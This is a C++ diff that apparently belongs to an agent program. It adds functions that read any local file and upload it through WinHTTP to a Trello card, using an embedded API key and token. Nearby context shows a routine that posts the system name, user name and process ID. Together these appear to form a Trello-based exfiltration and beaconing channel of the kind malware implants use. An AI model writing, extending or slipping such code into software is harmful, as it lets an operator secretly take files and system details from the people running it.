@@ -178,6 +178,163 @@ std::string GetPID() {
     return std::to_string(GetCurrentProcessId());
 }
 
+static std::string TrimPath(const std::string& path) {
+    size_t first = path.find_first_not_of(" \t\n\r\"'");
+    if (first == std::string::npos) return "";
+    size_t last = path.find_last_not_of(" \t\n\r\"'");
+    return path.substr(first, (last - first + 1));
+}
+
+static std::string BaseName(const std::string& path) {
+    size_t pos = path.find_last_of("/\\");
+    if (pos == std::string::npos) return path;
+    return path.substr(pos + 1);
+}
+
+
+// 5. Orchestration Function
+bool UploadFileToTrello(const std::string& filePath,
+    const std::string& cardId,
+    std::string& outAttachUrl,
+    std::string& outErrorMessage) {
+
+        FileReadResult fileRes = ReadLocalFile(filePath);
+        if (!fileRes.ok) {
+            outErrorMessage = "File Read Failed: " + fileRes.error;
+            return false;
+        }
+
+        std::wstring wServer = L"api.trello.com";
+        std::wstring wPath   = L"/1/cards/" + StringToWString(cardId) + 
+                L"/attachments?key=" + StringToWString(API_KEY) + 
+                L"&token=" + StringToWString(TOKEN);
+
+        std::string jsonResponse = HttpPostMultipart(
+            wServer.c_str(),
+            wPath.c_str(),
+            "file",
+            fileRes.fileName,
+            fileRes.data
+        );
+
+        if (jsonResponse.empty()) {
+            outErrorMessage = "WinHTTP POST request failed or returned empty response.";
+            return false;
+        }
+
+        if (!ExtractUrlFromJson(jsonResponse, outAttachUrl)) {
+            outErrorMessage = "Failed to parse URL from response: " + jsonResponse;
+            return false;
+        }
+
+    return true;
+}
+
+static FileReadResult ReadLocalFile(const std::string& path) {
+    FileReadResult result;
+    std::string filePath = TrimPath(path);
+    if (filePath.empty()) {
+        result.error = "Empty file path.";
+        return result;
+    }
+
+    DWORD attrs = GetFileAttributesA(filePath.c_str());
+    if (attrs == INVALID_FILE_ATTRIBUTES) {
+        result.error = "File not found. Error: " + std::to_string(GetLastError());
+        return result;
+    }
+    if (attrs & FILE_ATTRIBUTE_DIRECTORY) {
+        result.error = "Path is a directory, not a file.";
+        return result;
+    }
+
+    HANDLE hFile = CreateFileA(filePath.c_str(), GENERIC_READ, FILE_SHARE_READ,
+                               NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hFile == INVALID_HANDLE_VALUE) {
+        result.error = "Cannot open file. Error: " + std::to_string(GetLastError());
+        return result;
+    }
+
+    LARGE_INTEGER fileSize{};
+    if (!GetFileSizeEx(hFile, &fileSize) || fileSize.QuadPart <= 0) {
+        CloseHandle(hFile);
+        result.error = "File is empty or size query failed.";
+        return result;
+    }
+    if ((uint64_t)fileSize.QuadPart > TRELLO_ATTACHMENT_MAX_BYTES) {
+        CloseHandle(hFile);
+        result.error = "File too large (max 10 MB for Trello attachments).";
+        return result;
+    }
+
+    result.data.resize((size_t)fileSize.QuadPart);
+    DWORD bytesRead = 0;
+    if (!ReadFile(hFile, result.data.data(), (DWORD)result.data.size(), &bytesRead, NULL) ||
+        bytesRead != result.data.size()) {
+        CloseHandle(hFile);
+        result.error = "Failed to read file. Error: " + std::to_string(GetLastError());
+        result.data.clear();
+        return result;
+    }
+    CloseHandle(hFile);
+
+    result.fileName = BaseName(filePath);
+    result.ok = true;
+    return result;
+}
+
+std::string HttpPostMultipart(const wchar_t* server, const wchar_t* path,
+    const std::string& fieldName,
+    const std::string& fileName,
+    const std::vector<uint8_t>& data) {
+    
+    const std::string boundary = "----TrelloAgentBoundary7MA4YWxkTrZu0gW";
+
+    std::string headerPart =
+    "--" + boundary + "\r\n"
+    "Content-Disposition: form-data; name=\"" + fieldName +
+    "\"; filename=\"" + fileName + "\"\r\n"
+    "Content-Type: application/octet-stream\r\n\r\n";
+    std::string footerPart = "\r\n--" + boundary + "--\r\n";
+
+    std::vector<char> body;
+    body.reserve(headerPart.size() + data.size() + footerPart.size());
+    body.insert(body.end(), headerPart.begin(), headerPart.end());
+    body.insert(body.end(), data.begin(), data.end());
+    body.insert(body.end(), footerPart.begin(), footerPart.end());
+
+    WinHttpHandle session = WinHttpOpen(L"TrelloAgent/1.0",
+                WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+                WINHTTP_NO_PROXY_NAME,
+                WINHTTP_NO_PROXY_BYPASS, 0);
+    if (!session) return "";
+
+    WinHttpHandle connect = WinHttpConnect(session, server, INTERNET_DEFAULT_HTTPS_PORT, 0);
+    if (!connect) return "";
+
+    WinHttpHandle request = WinHttpOpenRequest(connect, L"POST", path,
+                        NULL, WINHTTP_NO_REFERER,
+                        WINHTTP_DEFAULT_ACCEPT_TYPES,
+                        WINHTTP_FLAG_SECURE);
+    if (!request) return "";
+
+    std::wstring contentType = L"Content-Type: multipart/form-data; boundary=" +
+    std::wstring(boundary.begin(), boundary.end()) + L"\r\n";
+
+    if (!WinHttpSendRequest(request, contentType.c_str(), -1,
+    body.data(), (DWORD)body.size(), (DWORD)body.size(), 0) ||
+    !WinHttpReceiveResponse(request, NULL))
+    return "";
+
+    std::string response;
+    DWORD bytesRead = 0;
+    char buffer[4096];
+    while (WinHttpReadData(request, buffer, sizeof(buffer), &bytesRead) && bytesRead > 0)
+    response.append(buffer, bytesRead);
+    return response;
+}
+
+
 std::string PostSystemConfig(const std::string& sysName,
                              const std::string& userName,
                              const std::string& pid) {
